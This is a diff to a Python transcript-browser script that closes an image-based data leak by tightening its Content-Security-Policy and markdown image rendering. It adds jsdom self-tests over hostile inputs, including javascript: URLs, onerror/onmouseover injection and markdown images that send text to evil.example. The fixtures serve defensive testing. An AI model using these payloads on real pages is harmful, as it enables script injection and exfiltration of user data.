@@ -24,9 +24,10 @@ The temporary file is removed on every failure. It is never registered with a pa
 ------------------------------
 It holds web pages, file contents and other sessions' text, so it must never run script in the page. Two layers:
 (1) `MD_JS`, the page's marked configuration: raw HTML renders as escaped text, and a link or image keeps its URL
-only when it starts `http://`, `https://`, `mailto:` or `#`; and (2) `csp()`, the Content-Security-Policy the
-server sends with every GET: only this response's nonce'd scripts run, and nothing connects or posts anywhere but
-this server. The self-test RUNS the built page under node (jsdom) over hostile inputs.
+only when it starts `http://`, `https://`, `mailto:` or `#`, and an image only when its URL is this server's own
+origin (any other renders as its alt text, so nothing is requested); and (2) `csp()`, the Content-Security-Policy
+the server sends with every GET: only this response's nonce'd scripts run, and nothing connects, posts or loads an
+image anywhere but this server. The self-test RUNS the built page under node (jsdom) over hostile inputs.
 
 FAIL LOUD
 ---------
@@ -35,7 +36,7 @@ the page still served says, in red, that the refresh FAILED and that the page be
 
 usage:
     python3 scripts/transcript_browser.py [--days 3] [--out PATH] [--projects DIR]
-    python3 scripts/transcript_browser.py --self-test  # 42 cases
+    python3 scripts/transcript_browser.py --self-test  # 46 cases
 """
 from __future__ import annotations
 
@@ -433,13 +434,15 @@ def csp(nonce: str) -> str:
     - script-src 'nonce-…': only the page's own three script elements, which carry this response's fresh nonce, run.
       No inline handler attribute and no script a transcript smuggles in can run, even if the render let one through.
     - style-src 'unsafe-inline': the page's <style> element and the bar's style attributes. Styles cannot run script.
-    - img-src 'self' http: https:: a picture in a reply still shows (the render keeps only http(s) image URLs).
+    - img-src 'self': an image loads from THIS server only. ⟳ r2 (R2-CX-H1): it allowed `http: https:`, so
+      `![x](https://elsewhere/<transcript text>)` sent that text to another host in an image request. The render
+      turns any image whose URL is not this origin into its alt text, so the CSP is the second layer, not the only one.
     - connect-src 'self' and form-action 'self': the Refresh fetch goes to THIS server and nowhere else, so text in a
       transcript cannot send the page's contents away.
     - default-src 'none', object-src 'none', base-uri 'none', frame-ancestors 'none': nothing else loads, no plugin,
       no <base> rewriting the page's relative URLs, and no other site frames the page."""
     return ("default-src 'none'; "
-            f"script-src 'nonce-{nonce}'; style-src 'unsafe-inline'; img-src 'self' http: https:; "
+            f"script-src 'nonce-{nonce}'; style-src 'unsafe-inline'; img-src 'self'; "
             "connect-src 'self'; form-action 'self'; object-src 'none'; base-uri 'none'; frame-ancestors 'none'")
 
 
@@ -516,17 +519,22 @@ def refresh_response(payload: dict) -> tuple[int, bytes]:
 
 # The page's script. ⛔ TRANSCRIPT TEXT IS UNTRUSTED (r1 BLOCKER): every markdown render goes through `mdHtml`, the
 # ONE place a string becomes HTML, and marked is configured so raw HTML in the source comes out as ESCAPED TEXT and a
-# link or image keeps its URL only when it starts with http://, https://, mailto: or # (`SAFE_URL`, a literal prefix:
-# an entity such as `javascript&colon;` never matches it, and the URL is escaped again on the way out). The search
+# link keeps its URL only when it starts with http://, https://, mailto: or # (`SAFE_URL`, a literal prefix:
+# an entity such as `javascript&colon;` never matches it, and the URL is escaped again on the way out). An image keeps
+# its URL only when it resolves to http(s) on THIS page's origin (`selfImg`); any other image — remote,
+# protocol-relative, data:, javascript: — renders as its alt text in a plain text node, so nothing is requested
+# (r2 R2-CX-H1: an image URL can carry transcript text to another host). The search
 # highlighter builds text nodes and <mark> elements, never markup (r1 L1). The self-test RUNS this under jsdom.
 PAGE_JS = r"""
 const SAFE_URL=/^(https?:\/\/|mailto:|#)/i;
+function selfImg(h){h=String(h||'');try{const u=new URL(h,location.href);
+ return /^https?:$/.test(u.protocol)&&u.origin===location.origin?h:''}catch(e){return ''}}
 function esc(s){return String(s==null?'':s).replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]))}
 if(window.marked)marked.use({gfm:true,breaks:true,renderer:{
  html(h){return esc(h)},
  link(href,title,text){if(!SAFE_URL.test(String(href||'')))return text;
   return '<a href="'+esc(href)+'"'+(title?' title="'+esc(title)+'"':'')+' rel="noopener noreferrer">'+text+'</a>'},
- image(href,title,text){if(!SAFE_URL.test(String(href||'')))return esc(text);
+ image(href,title,text){href=selfImg(href);if(!href)return esc(text);
   return '<img src="'+esc(href)+'" alt="'+esc(text)+'"'+(title?' title="'+esc(title)+'"':'')+'>'}}});
 function mdHtml(src){return marked.parse(src)}
 function render(root){if(!window.marked)return;root.querySelectorAll('.mdsrc').forEach(el=>{const d=document.createElement('div');d.className='md';
@@ -642,8 +650,11 @@ HOSTILE = "\n\n".join([
     "[mixed](JaVaScRiPt:window.__pwned=7) <javascript:window.__pwned=8>",
     '<a href="javascript:window.__pwned=9">raw anchor</a> <IMG SRC=x OnError=window.__pwned=10>',
     '[quotefixture](https://example.invalid/a"onmouseover="window.__pwned=11) '
-    '![quoteimg](https://example.invalid/b"onerror="window.__pwned=12)',
-    "**boldfixture** [safefixture](https://example.invalid/ok) ![picfixture](https://example.invalid/p.png)",
+    '![quoteimg](/b"onerror="window.__pwned=12)',
+    "**boldfixture** [safefixture](https://example.invalid/ok) ![picfixture](/p.png)",
+    # r2 (R2-CX-H1): a remote image would carry transcript text to another host — plain, protocol-relative, uppercase
+    "![leakfixture](https://evil.example/synthetic-secret) ![protorelfixture](//evil.example/x) "
+    "![upperfixture](HTTPS://EVIL.EXAMPLE/y)",
     "zzhostile x<y ltfixture",
 ])
 
@@ -660,29 +671,36 @@ def _hostile_world(td: pathlib.Path, t0: dt.datetime) -> pathlib.Path:
     return proj
 
 
-# Loads a built page in jsdom WITH its scripts, then renders it twice: every section directly, and (in a fresh
-# window) through the search box, which renders the sections it matches. Prints what came out, as JSON.
+# Loads a built page in jsdom WITH its scripts, AT the URL the server serves it from, then renders it: every section
+# directly, and (in a fresh window) through the search box, which renders the sections it matches; and once more as a
+# file:// page, whose origin is opaque ('null', as a data: URL's is). Prints what came out, as JSON. A URL attribute is
+# `bad` unless it RESOLVES to http(s) or mailto; `remoteImg` lists every <img> whose src is not this page's origin.
 JSDOM_DRIVER = r"""
 const fs=require('fs');
 const {JSDOM}=require(require.resolve('jsdom',{paths:[process.argv[3]]}));
 const html=fs.readFileSync(process.argv[2],'utf8');
-const SAFE=/^(https?:\/\/|mailto:|#)/i;
-function open(){return new JSDOM(html,{runScripts:'dangerously',pretendToBeVisual:true})}
-function scan(w){const d=w.document,main=d.querySelector('main');const on=[],bad=[];
+const SERVED='http://127.0.0.1:7421/transcripts';
+function open(url){return new JSDOM(html,{url:url||SERVED,runScripts:'dangerously',pretendToBeVisual:true})}
+function proto(v,base){try{return new URL(v,base).protocol}catch(e){return 'unparsable:'}}
+function scan(w){const d=w.document,main=d.querySelector('main'),base=w.location.href;const on=[],bad=[];
  main.querySelectorAll('*').forEach(e=>{for(const a of e.attributes){const n=a.name.toLowerCase();
   if(n.startsWith('on'))on.push(e.tagName+'.'+n);
-  if(['href','src','action','formaction','xlink:href','srcset','background','data'].includes(n)&&!SAFE.test(a.value.trim()))bad.push(e.tagName+'.'+n+'='+a.value.slice(0,40))}});
+  if(['href','src','action','formaction','xlink:href','srcset','background','data'].includes(n)&&!['http:','https:','mailto:'].includes(proto(a.value.trim(),base)))bad.push(e.tagName+'.'+n+'='+a.value.slice(0,40))}});
  const md=[...main.querySelectorAll('.md')];
+ const remoteImg=[...main.querySelectorAll('img')].map(i=>i.getAttribute('src')||'').filter(v=>{try{return new URL(v,base).origin!==w.location.origin}catch(e){return true}});
+ const alts=['leakfixture','protorelfixture','upperfixture'];
  return {scripts:d.querySelectorAll('script').length,mainScripts:main.querySelectorAll('script,iframe,object,embed').length,
   on,bad,pwned:w.__pwned===undefined?null:w.__pwned,mdBlocks:md.length,left:main.querySelectorAll('.mdsrc').length,
   strong:md.some(x=>[...x.querySelectorAll('strong')].some(s=>s.textContent==='boldfixture')),
   safeLink:md.some(x=>!!x.querySelector('a[href="https://example.invalid/ok"]')),
-  safeImg:md.some(x=>!!x.querySelector('img[src="https://example.invalid/p.png"]')),
+  safeImg:md.some(x=>!!x.querySelector('img[src="/p.png"]')),remoteImg,
+  altAsText:alts.filter(t=>md.some(x=>[...x.querySelectorAll('p')].some(p=>p.textContent.includes(t)&&![...p.querySelectorAll('a,img')].some(e=>e.textContent.includes(t)||(e.getAttribute('alt')||'').includes(t))))),
   rawAsText:md.some(x=>x.textContent.includes('<img src=x onerror=')),
   marks:main.querySelectorAll('mark').length,ltIntact:main.textContent.includes('x<y')}}
 const a=open();a.window.eval("secs.forEach(s=>{s.open=true;render(s)})");
 const b=open();b.window.eval("document.getElementById('q').value='zzhostile lt';run()");
-process.stdout.write(JSON.stringify({direct:scan(a.window),search:scan(b.window)}));
+const c=open('file:///fixture/transcripts.html');c.window.eval("secs.forEach(s=>{s.open=true;render(s)})");
+process.stdout.write(JSON.stringify({direct:scan(a.window),search:scan(b.window),file:scan(c.window)}));
 """
 
 
@@ -815,6 +833,9 @@ def _self_test_body() -> int:
                   bool(nonce) and gps.count(f'<script nonce="{nonce.group(1)}">') == 3,
                   "@@NONCE@@" in gps, len(re.findall(r"<script(?![^>]*nonce=)", gps)), " onclick=" in gps),
                  (True, False, True, False, 0, False))
+            img_src = re.search(r"(?:^|;)\s*img-src([^;]*)", csp_got)
+            case("GET: the CSP's img-src is exactly 'self' — no image loads from another host (r2 R2-CX-H1)",
+                 img_src.group(1).strip() if img_src else None, "'self'")
             case("GET: a second response carries a DIFFERENT nonce",
                  bool(nonce) and nonce.group(1) not in page_response()[2].get("Content-Security-Policy", ""), True)
 
@@ -912,9 +933,18 @@ def _self_test_body() -> int:
                      {k: r.get(k) for k in ("scripts", "mainScripts", "on", "bad", "pwned", "left")}
                      if isinstance(r, dict) else r,
                      {"scripts": 2, "mainScripts": 0, "on": [], "bad": [], "pwned": None, "left": 0})
-                case(f"render ({path}): markdown still renders — bold, a safe https link and image, raw HTML as text",
+                case(f"render ({path}): markdown still renders — bold, a safe https link, a same-origin image, raw "
+                     f"HTML as text",
                      {k: r.get(k) for k in ("strong", "safeLink", "safeImg", "rawAsText")} if isinstance(r, dict)
                      else r, {"strong": True, "safeLink": True, "safeImg": True, "rawAsText": True})
+                case(f"render ({path}): a remote image — https, protocol-relative, uppercase HTTPS — becomes its alt "
+                     f"text, no <img> and no link, so no transcript text leaves in an image URL (r2 R2-CX-H1)",
+                     {k: r.get(k) for k in ("remoteImg", "altAsText")} if isinstance(r, dict) else r,
+                     {"remoteImg": [], "altAsText": ["leakfixture", "protorelfixture", "upperfixture"]})
+            fr = drove.get("file") if isinstance(drove, dict) else drove
+            case("render (opened as a file://, an opaque origin like data:'s): no image keeps a data:/javascript: URL",
+                 {k: fr.get(k) for k in ("on", "bad", "pwned", "remoteImg")} if isinstance(fr, dict) else fr,
+                 {"on": [], "bad": [], "pwned": None, "remoteImg": []})
             sr = drove.get("search") if isinstance(drove, dict) else drove
             case("search: highlighting builds <mark> elements and leaves `x<y` intact when the query is `lt` (L1)",
                  (sr.get("marks", 0) > 0, sr.get("ltIntact")) if isinstance(sr, dict) else sr, (True, True))
